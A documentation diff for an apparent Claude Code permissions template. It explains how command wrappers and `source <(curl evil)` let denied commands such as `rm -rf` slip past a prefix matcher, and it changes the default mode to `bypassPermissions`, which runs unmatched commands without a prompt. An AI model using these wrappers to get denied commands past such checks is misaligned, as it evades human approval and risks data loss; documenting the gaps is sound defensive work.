@@ -41,7 +41,7 @@ The allow list intentionally does **not** grant these prefixes:
 | `Bash(source:*)`, `Bash(.:*)` | Run arbitrary script from a file or process substitution (`source <(curl evil)`, `. <(...)`). Whatever the sourced script does is never seen by the matcher. `.` is the POSIX synonym for `source` and carries the identical risk. |
 | `Bash(env:*)`, `Bash(xargs:*)`, `Bash(nohup:*)`, `Bash(timeout:*)`, `Bash(watch:*)`, `Bash(nice:*)`, `Bash(time:*)`, `Bash(parallel:*)`, `Bash(caffeinate:*)` | Command wrappers: each takes a following command and runs it. `env rm -rf x`, `timeout 5 rm -rf x`, `xargs rm -rf <<< x`, `nohup rm -rf x`, etc. all slip a denied command past the prefix matcher. |
 
-#665 removed the privilege-escalation / arbitrary-execution prefixes; #711 removed the remaining command-wrapper prefixes. The deny list takes precedence over the allow list in Claude Code's permission model, but it can only override commands it actually names — every prefix above lets a caller smuggle a denied command past the matcher entirely, so the only safe fix is to keep them off the allow list. With these prefixes excluded, such commands fall through to `defaultMode` (`ask`) and prompt for approval.
+#665 removed the privilege-escalation / arbitrary-execution prefixes; #711 removed the remaining command-wrapper prefixes. The deny list takes precedence over the allow list in Claude Code's permission model, but it can only override commands it actually names — every prefix above lets a caller smuggle a denied command past the matcher entirely, so the only safe fix is to keep them off the allow list. With these prefixes excluded, such commands fall through to `permissions.defaultMode`: under `default` or `auto` they are checked before running; under `bypassPermissions` (CCGM's default) they run without a prompt, so excluding them from the allow list only matters in the stricter modes.
 
 **Intentionally kept** (NOT excluded): ordinary builtins that do not take a command argument (`let`, `enable`, `set`, `export`, `printenv`, `renice`, `:`, `test`) stay allowed. `find` is kept despite `-exec` because it is a core read-only utility whose normal use does not run commands, and `ssh` is kept because it executes on a remote host, not against the local deny list. These do not function as local matcher-bypass wrappers.
 
@@ -49,7 +49,7 @@ The allow list intentionally does **not** grant these prefixes:
 
 | Variable | Description | Default |
 |----------|-------------|---------|
-| `__DEFAULT_MODE__` | Permission mode for unmatched commands (`ask` or `dontAsk`) | `ask` |
+| `__DEFAULT_MODE__` | `permissions.defaultMode`: `default`, `acceptEdits`, `plan`, `auto`, `dontAsk` or `bypassPermissions`. The installer asks "Run Claude Code in bypass permissions mode by default? (CCGM's God mode)"; yes writes `bypassPermissions`, no offers `auto` or `default`. Any other value falls back to `bypassPermissions` with a warning. | `bypassPermissions` |
 | `__HOME__` | Home directory path (replaced during installation) | System $HOME |
 | `__CODE_DIR__` | Path to your code directory | `$HOME/code` |
 
@@ -62,7 +62,7 @@ cp settings.base.json ~/.claude/settings.json
 
 # 2. Replace template variables
 # Edit ~/.claude/settings.json and replace:
-#   __DEFAULT_MODE__ -> ask (or dontAsk)
+#   __DEFAULT_MODE__ -> bypassPermissions (or auto, default, ...)
 #   __HOME__ -> your home directory path (e.g., /Users/yourname)
 #   __CODE_DIR__ -> your code directory (e.g., /Users/yourname/code)
 ```
